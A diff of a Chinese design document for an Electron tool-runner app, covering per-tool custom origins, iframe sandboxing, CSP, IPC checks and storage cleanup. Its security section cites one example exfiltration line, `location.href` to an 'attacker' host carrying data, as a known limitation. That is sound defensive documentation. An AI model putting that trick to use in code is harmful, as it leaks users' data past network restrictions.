@@ -92,6 +92,37 @@ flowchart LR
 
 ### 3.4 运行工具
 
+工具打开有两条路径：桌面版使用按工具隔离的原生源，浏览器预览使用自包含的降级文档。
+
+#### 桌面版：按工具分配独立源
+
+```mermaid
+flowchart TD
+  A[IndexedDB files] --> B[preload -> mountTool IPC]
+  B --> C[主进程校验 ID、入口、路径、数量与体积]
+  C --> D[写入 userData/tool-runtime/id]
+  D --> E[iframe src = app://tool-id.alp0tool/entry]
+  E --> F[protocol handler 原始提供文件<br/>无 network 时附带 CSP 响应头]
+  F --> G[工具按标准 Web 方式运行]
+  G --> H[ES module / fetch / XHR / Worker<br/>localStorage / sessionStorage / IndexedDB]
+```
+
+- 每个工具得到稳定且互不相同的源 `app://tool-<id>.alp0tool`；工具箱自己是 `app://bundle`。
+  两者 scheme 相同但 host 不同，因此是跨源关系。
+- 打开工具时，渲染进程从 IndexedDB 读取文件并调用 `alp0:mount-tool`；主进程把包写入
+  `userData/tool-runtime/<id>`（先写临时目录再替换），随后 iframe 直接加载工具入口。
+  工具更新时重新挂载文件，但保留同源源存储。
+- iframe 带 `allow-scripts allow-forms allow-modals allow-same-origin`（按权限追加 `allow-downloads`），
+  仍不含 `allow-top-navigation` 或 `allow-popups`。因为工具源与工具箱源不同，`allow-same-origin` 只让工具
+  访问自己的源和存储，不能访问工具箱。
+- 主进程的 `app` 协议处理程序直接按原始路径返回文件：HTML 不再内联，`fetch`、XHR、动态 import、动态插入的
+  脚本/样式/图片、Worker 与包内子页面都走 Chromium 原生加载。未声明 `network` 时，所有工具响应都带 CSP
+  响应头，只允许工具自身源、`data:` 与 `blob:`；响应头也加在脚本上，Worker 因而继承同一策略。
+- 桌面端还为工具提供原生 `localStorage`、`sessionStorage`、`IndexedDB`。存储归属于工具源，
+  不写进 `tool-runtime` 文件镜像本身。
+
+#### 浏览器预览：自包含降级文档
+
 ```mermaid
 flowchart TD
   A[IndexedDB files] --> B[buildRuntimeDocument]
@@ -104,15 +135,16 @@ flowchart TD
   H --> F
 ```
 
-为什么不是“Service Worker 提供 HTTP 风格工具 URL”：
+浏览器预览为什么不用 Service Worker 或 `allow-same-origin`：
 
 - 在 Chromium 中，带 `sandbox` 属性的 iframe 导航会绕过同源 Service Worker；
 - 若给 iframe 加 `allow-same-origin` 以便被 Service Worker 接管，工具就能访问工具箱的本地数据，违反隔离目标。
 
-当前方案把工具在打开时转换为一个自包含文档，用 Blob URL 放进 iframe。这样：
+桌面版因此改为给每个工具一个独立的自定义源，由主进程直接提供文件；这样 `allow-same-origin` 只开放工具源，
+同时获得原生模块、动态资源与存储能力。浏览器预览仍把一个无 same-origin 权限的 Blob 文档放入 sandbox：
 
 - 不依赖 Service Worker，不要求 HTTPS 工具主机；
-- iframe 可以使用纯 sandbox（不加 `allow-same-origin`），工具获得 opaque origin；
+- iframe 不带 `allow-same-origin`，工具获得 opaque origin，没有工具存储；
 - ZIP 中的多文件资源通过静态内联 + 受限本地 fetch bridge 工作；
 - 相对模块 import、XHR、动态脚本加载等不被支持，在规范中明确列为限制。
 
@@ -151,6 +183,26 @@ sequenceDiagram
 浏览器预览（`pnpm dev` / `pnpm preview`）没有这一桥接，所以只能本地导入与运行、浏览目录；界面会提示改用
 `pnpm desktop`。这属于有意设计的降级，而不是静默失败。
 
+### 3.6 桌面工具挂载与清理
+
+- preload 只在顶层 frame 暴露 `alp0Desktop.mountTool` 与 `alp0Desktop.deleteTool`；IPC 再次检查 sender 为
+  `app://bundle/`，工具 ID、HTML 入口、相对路径、文件数量和总字节数（3000 个文件 / 220 MiB）。
+- 文件先写入临时目录，再整体替换 `userData/tool-runtime/<id>`；只有写入成功后才在内存中登记该工具，并为
+  `app://tool-<id>.alp0tool` 提供文件。IndexedDB 仍是本机工具安装记录的来源，文件镜像只是运行时副本，
+  每次打开都会重新挂载。
+- 工具协议处理程序按原始路径返回文件（`Cache-Control: no-store`、正确 MIME、`Range`/`HEAD`、防路径穿越），
+  无网络权限时附加 CSP。`__alp0_cleanup__` 页面独立于文件挂载提供，用于清理源存储。
+- **清理存储必须发生在正确的存储分区**：工具 iframe 嵌入在 `app://bundle` 顶层站点下，Chromium 会按顶层
+  站点分区保存其 localStorage / IndexedDB。Electron 45 中直接调用
+  `session.clearData({ origins: [...] })` 无法清除这种自定义源分区存储；因此删除工具时，主进程会在应用
+  页面里临时创建一个隐藏的清理 iframe（仍位于 `app://bundle` 顶层站点），让清理页在工具源内清除
+  localStorage、sessionStorage、IndexedDB 与 Cache Storage，并用带随机 token 的 postMessage 确认完成，
+  然后再删除运行时目录。
+- 主窗口禁止子 frame 导航回 `app://bundle`，避免工具把工具箱页面加载进自己的 iframe；顶层导航也只允许
+  `app://bundle`，外部链接交给系统浏览器。
+- 工具源不启用 Service Worker；Chromium 对 `app://` 自定义源的 cookie 不提供持久化。依赖 Service Worker
+  或 cookie 的工具应改用 localStorage / IndexedDB，或在后续版本增加显式适配层。
+
 ## 4. 存储
 
 ### 4.1 localStorage
@@ -172,24 +224,52 @@ sequenceDiagram
 `source` 区分 `release`（保存 repository / releaseTag / releaseUrl）与 `import`（保存原始文件名）。
 两个 store 在一个事务里更新，删除/清空同样覆盖两者。
 
+### 4.3 工具运行时存储（桌面版）
+
+- 工具拥有独立源 `app://tool-<id>.alp0tool`；其 `localStorage`、`sessionStorage` 与 `IndexedDB` 由 Chromium
+  原生保存，按工具源隔离，天然按顶层工具箱站点分区。数据跨应用重启和工具版本更新保留。
+- 工具文件镜像位于 `userData/tool-runtime/<id>`，只是运行时副本；卸载/清空工具会删除它并清理工具源存储。
+- 浏览器预览没有工具源，也不提供持久化工具存储；应用自身的 localStorage / IndexedDB 仍只属于
+  `app://bundle`，工具无法访问。
+
 ## 5. 运行安全模型
 
-- iframe 固定带 `sandbox="allow-scripts allow-forms allow-modals"`，`downloads` 权限会追加
-  `allow-downloads`；从来没有 `allow-same-origin`、`allow-top-navigation` 或 `allow-popups`；
-- 工具文档的 origin 是 opaque，不能读取父页面 DOM、cookie、localStorage 或工具箱 IndexedDB；
-- 未声明 `network` 时，文档 `<head>` 最前面注入 CSP：默认拒绝一切、脚本/样式仅允许 inline/data/blob、
-  资源仅允许 data/blob、`connect-src 'none'`、`form-action 'none'`；
-- 工具自带的 CSP 与 `<base>` 会被移除，无网络权限时 meta refresh 也会被移除；
-- 本地 fetch bridge 校验 `event.source`，且只查询**当前工具**的文件表，不能跨工具读取；
-- bridge 只支持 GET/HEAD；不支持 XHR。
+- **iframe 沙箱**：
+  - 桌面版：`allow-scripts allow-forms allow-modals allow-same-origin`，`downloads` 权限追加
+    `allow-downloads`；
+  - 浏览器预览：`allow-scripts allow-forms allow-modals`，`downloads` 权限追加 `allow-downloads`；
+  - 两者都不授予 `allow-popups`、顶层导航，也不使用 `allow-same-origin` 访问工具箱源。
+- **源隔离**：
+  - 桌面版工具源是 `app://tool-<id>.alp0tool`，与工具箱 `app://bundle` 和其他工具均跨源。
+    工具的 `allow-same-origin` 只允许访问自己的源、DOM 与 localStorage / IndexedDB；
+    它读取父页面 DOM、工具箱 localStorage/IndexedDB 或 cookie 时会被同源策略阻止。
+  - 浏览器预览是 opaque origin，既不能读取工具箱数据，也没有自己的持久化存储。
+  - 主进程只会向工具源提供已挂载工具的包文件；协议 handler 校验路径并拒绝路径穿越。
+- **网络策略**：
+  - 桌面版未声明 `network` 时，对所有工具响应下发 CSP：只允许工具自身源、`data:`、`blob:`，
+    `connect-src` 也只允许自身源与 `data:`/`blob:`；外部脚本、样式、图片、字体、媒体以及
+    `fetch` / XHR / WebSocket / EventSource 被阻止。脚本响应也带该 CSP，Worker 继承同一策略。
+  - 浏览器预览未声明 `network` 时，在文档 `<head>` 注入只允许 inline/data/blob 与本地 bridge 的 CSP。
+  - 两种模式中“无网络权限”都不能可移植地禁止页面导航；恶意工具仍可能用
+    `location.href = "https://attacker/?data=..."` 把数据带到外部。因此发布仓库应只收录可信工具，
+    导入未知 HTML/ZIP 前请自行审计。
+- **运行时边界**：
+  - 工具文档无法使用 `file://`、Node.js 或工具以外的文件路径；桌面版的文件读取由主进程在挂载时完成。
+  - 主进程只在顶层 frame 暴露 preload API，工具 iframe 不得到 `window.alp0Desktop`；
+    IPC 校验 sender frame、工具 ID、入口和文件路径。主窗口只允许顶层导航到 `app://bundle`，
+    外部链接交给系统浏览器，并阻止子 frame 导航回 `app://bundle`。
+  - 工具源存储按工具隔离；删除或清空工具时使用顶层站点下的清理 iframe 清除工具存储，避免分区存储残留。
+  - 桌面版保留工具自带的 CSP 与 `<base>`，无网络时额外叠加响应头 CSP；浏览器预览会移除这些内容，
+    由运行时接管。
+- **浏览器预览的本地 bridge**：只响应 `event.source` 为当前 iframe 的请求，并且只查询**当前工具**的文件表；
+  只支持 GET/HEAD。
 
 安全边界与已知限制：
 
-- “无网络权限”阻止脚本网络 API 与远程资源，但无法可移植地禁止页面导航；恶意工具仍可能用
-  `location.href = "https://attacker/?data=..."` 把数据带到外部。因此发布仓库应只收录可信工具，
-  导入未知 HTML/ZIP 前请自行审计；
-- 工具页面没有 same-origin，所以依赖 localStorage/IndexedDB 的工具需要改为内存状态或等待未来的宿主存储桥；
-- 工具代码里有 `eval` 等能力（CSP 允许），这是运行任意工具所必需的能力；不要把工具箱当作不可信代码的通用执行环境。
+- 桌面版自定义 `app://` 源目前不持久化 cookie，也不启用 Service Worker；工具应使用 localStorage /
+  sessionStorage / IndexedDB 保存本地状态。
+- 工具代码有 `eval` 等能力（CSP 允许），这是运行任意工具所必需的能力；工具箱不是不可信代码的通用执行环境。
+- 发布物没有签名或发布者身份验证；本地导入文件也应来自可信来源。
 
 ## 6. 目录与状态管理
 
@@ -198,21 +278,26 @@ sequenceDiagram
 - 已安装：`useInstalled()` 读取 IndexedDB，所有写操作完成后刷新列表；
 - 全局操作状态：按工具 `id` 追踪 `install / remove / import` 忙碌状态，避免并发覆盖；
 - Toast：成功/失败/信息三态，错误停留更久。
-- 平台桥：`src/lib/platform.ts` 在检测到 `window.alp0Desktop` 时走 Electron IPC，否则回退到浏览器 `fetch`；
-  浏览器回退会在错误信息里说明 CORS 限制，`DiscoverPage` 也会显示预览模式提示。
+- 平台桥：`src/lib/platform.ts` 在检测到 `window.alp0Desktop` 时走 Electron IPC（下载资产、挂载工具、
+  清理工具数据），否则回退到浏览器 `fetch` 与自包含 Blob 运行时。浏览器回退会在错误信息里说明 CORS 限制，
+  `DiscoverPage` 会显示预览模式提示，`ToolRuntimePage` 根据是否存在 `mountTool` 选择原生源或降级运行时。
 
 ## 7. 测试和构建
 
 - 核心包：Vitest，覆盖 schema、SemVer、Base64、HTML 元数据、Release 解析、ZIP/HTML 产物与路径安全；
-- 应用：Vitest + happy-dom，覆盖导入表单规则、运行文档构建器、格式化/搜索/路由辅助函数；
+- 应用：Vitest + happy-dom，覆盖导入表单规则、运行文档构建器、平台桥（下载/挂载/清理、原生工具 URL）、
+  sandbox 参数、格式化/搜索/路由辅助函数；
 - 根命令：
   - `pnpm typecheck`：所有工作区包 + 脚本；
+  - `pnpm syntax:desktop`：检查 Electron 主进程/preload/打包脚本语法；
   - `pnpm test`：核心包 + 应用单测；
   - `pnpm build`：生产构建；
   - `pnpm validate:tools`：没有工具时成功并提示为空。
 - 开发时浏览器端验证（Edge Chromium + Playwright）覆盖：导入 ZIP/HTML、缺少元数据补全、本地 fetch bridge、
   iframe 隔离与 CSP、Release 安装/更新（目录 API 与资产均使用路由模拟）；
-- Electron 桌面端使用真实公开 GitHub Release 资产验证主进程下载桥，并验证窗口、自定义协议与 preload 边界；
+- Electron 桌面端验证：真实公开 GitHub Release 资产下载、preload 边界、独立工具源、ES module 与动态 import、
+  fetch/XHR/Range、动态脚本/样式/图片、Worker、localStorage/sessionStorage/IndexedDB、
+  CSP 拦截外部连接、跨重启持久化、移除工具后的存储清理、剪贴板权限与便携打包版启动。
   端到端脚本不随默认测试命令发布。
 
 ## 8. 移动端计划（Android / HarmonyOS）
@@ -222,14 +307,15 @@ sequenceDiagram
 1. **`@alp0/tool-core`**：纯 TypeScript 领域包，包含规范、版本、打包与 Release 协议；
    可通过 JS runtime/桥接复用，或在 ArkTS/Kotlin 侧按同一 JSON Schema 与规则重写。
 2. **工具格式不变**：ZIP/HTML 工具在移动端运行于 WebView/Web 组件，不需要为每个工具单独移植 UI。
-3. **平台适配器**：网页端的 localStorage/IndexedDB/GitHub fetch/Blob iframe 由移动端替换为
-   文件系统或数据库、平台 HTTP、原生 WebView 容器。
+3. **平台适配器**：应用存储、GitHub fetch 和工具运行容器替换为移动端原生存储、平台 HTTP 与
+   WebView/Web 组件；工具运行容器需要复现桌面端的“每工具独立源 + 可清理存储”模型。
 
 建议演进：
 
-- 短期：用 Android WebView / HarmonyOS `Web` 组件嵌入当前工具箱页面，用原生外壳补上文件选择、存储和更新；
-- 中期：把工具运行文档构建器（`runtime-document.ts`）与 bridge 协议抽成 `@alp0/tool-runtime`，
-  不依赖 React，网页和 WebView 共用；
+- 短期：用 Android WebView / HarmonyOS `Web` 组件嵌入当前工具箱页面，用原生外壳补上文件选择、存储和更新，
+  并为每个工具建立独立源（本地 HTTP 服务、自定义 scheme 或平台支持的等价机制）；
+- 中期：把工具源挂载约定、清理协议与运行文档构建器（浏览器降级用）抽成 `@alp0/tool-runtime`，
+  不依赖 React，网页、桌面和 WebView 复用；
 - 长期：原生 UI（React Native/ArkUI）只复用 `@alp0/tool-core` 与工具运行器；平台特有能力（通知、剪贴板、
   文件系统、后台更新）做成显式权限与宿主 API，而不是放进工具页面。
 
@@ -237,6 +323,8 @@ sequenceDiagram
 
 - 移动浏览器/WebView 对 sandbox、Blob URL、下载、剪贴板和文件选择行为存在差异，需要在目标 WebView 上做矩阵测试；
 - 目录缓存和已安装工具应迁移到原生存储，避免 WebView 数据被清理导致安装丢失；
+- 工具的 localStorage / IndexedDB 需要按工具源或 WebView 存储分区隔离；移除工具时按与桌面版相同的
+  “先清源存储、再删文件镜像”顺序清理，避免残留；
 - 系统级网络权限可以在宿主层加强工具级“无网络”承诺，弥补网页 CSP 无法禁止页面导航的缺口；
 - 移动端原生网络栈同样不受浏览器 CORS 限制，可直接从 Releases 下载资产，不需要复刻桌面 IPC；
 - 发布协议与 `minToolboxVersion` 可直接沿用，移动端只需实现自己的目录读取器。
